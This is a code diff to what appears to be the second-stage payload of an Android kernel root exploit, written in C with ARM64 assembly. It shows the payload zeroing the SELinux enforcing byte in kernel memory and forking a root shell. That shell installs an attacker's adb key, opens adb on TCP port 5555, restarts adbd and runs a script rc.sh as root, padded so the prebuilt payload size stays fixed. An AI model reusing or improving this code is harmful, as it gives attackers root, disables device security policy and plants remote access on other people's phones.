@@ -22,7 +22,7 @@ static void ps(const char*s){u64 n=0;while(s[n])n++;register u64 x0 asm("x0")=1;
 static char xc(int v){return v<10?'0'+v:'a'+v-10;}
 static void ph(u32 v){char b[9];for(int i=7;i>=0;i--){b[i]=xc(v&0xf);v>>=4;}b[8]=0;ps(b);}
 
-static const volatile u8 pad[6] __attribute__((section(".pad"),used)) = {0x01,0x01,0x01,0x01,0x01,0x01};
+static const volatile u8 pad[6] __attribute__((section(".pad"),used)) = {0x0b,0x01,0x01,0x01,0x01,0x01};
 #define IT 0x42b61280UL
 #define DELTA 0xffffff7fc0000000UL
 
@@ -104,10 +104,13 @@ __attribute__((section(".text.stage2"),used))void stage2(void){
      __asm__ volatile("svc #0":"+r"(r):"r"(n):"memory");
      ps("UID ");ph((u32)r);ps("\n");}
 
-    /* Disable SELinux */
+    /* Disable SELinux — write only the u8 enforcing byte. A 32-bit zero
+       also clobbers checkreqprot/initialized, leaving the policy
+       "not initialized": new files get no label and restorecon/pm install
+       fail with "Failed rename". */
     {u64 sep=0x42cbd8b8UL;
      u64 sa=rp(sep&~0xfffUL);
-     *(volatile u32*)(sa+(sep&0xfff))=0;
+     *(volatile u8*)(sa+(sep&0xfff))=0;
      ps("SID\n");}
 
     /* Fork root child — inherits patched cred. execve errno on fail. */
@@ -118,11 +121,14 @@ __attribute__((section(".text.stage2"),used))void stage2(void){
        ps("CH\n");
        char pbuf[16]="/system/bin/sh",cbuf[4]="-c";
        char mbuf[512];
+       /* Ends by running rc.sh (written by root_adb.js) as root. The 42
+          trailing spaces keep this string at 339 bytes so the stage2
+          .rodata layout and prebuilt payload size stay unchanged. */
        const char*src="echo -1000>/proc/self/oom_score_adj;echo R>rc_out.txt;id>>rc_out.txt;"
          "cp adbkey.pub /data/misc/adb/adb_keys;chmod 644 /data/misc/adb/adb_keys;"
          "echo -n u:r:adbd:s0>/proc/self/attr/current;setprop service.adb.tcp.port 5555;"
-         "echo -n u:r:usbd:s0>/proc/self/attr/current;setprop ctl.restart adbd;sleep 1;"
-         "pidof adbd>>rc_out.txt;chmod 644 rc_out.txt";
+         "echo -n u:r:usbd:s0>/proc/self/attr/current;setprop ctl.restart adbd;sh rc.sh;"
+         "                                          ";
        int i=0;while(src[i]&&i<511){mbuf[i]=src[i];i++;}mbuf[i]=0;
        const char*v[]={pbuf,cbuf,mbuf,0};
        register u64 e0 asm("x0")=(u64)v[0];register u64 e1 asm("x1")=(u64)v;
